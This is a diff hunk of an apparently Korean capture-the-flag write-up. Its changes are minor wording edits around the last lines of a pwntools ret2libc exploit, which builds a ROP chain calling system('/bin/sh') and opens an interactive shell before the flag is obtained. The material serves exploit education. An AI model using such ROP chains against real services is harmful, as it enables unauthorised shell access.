@@ -54,9 +54,7 @@ payload2 = buf+rbp+pop_rdi_ret+binsh_addr+ret+system
 p.sendline(payload2)
 p.interactive()
 ```
-따라서 puts() 함수 주소를 출력하는 ROP와 libc base를 계산하여 system(”/bin/sh”)을 수행하는 코드를 실행함
-<empty-block/>
+따라서 puts() 함수 주소를 출력하는 ROP와 libc base를 계산하여 system(”/bin/sh”)을 수행하는 코드를 실행하면
 ![](3341b089da.png)
 플래그를 얻을 수 있다.
 # Notes
-<empty-block/>
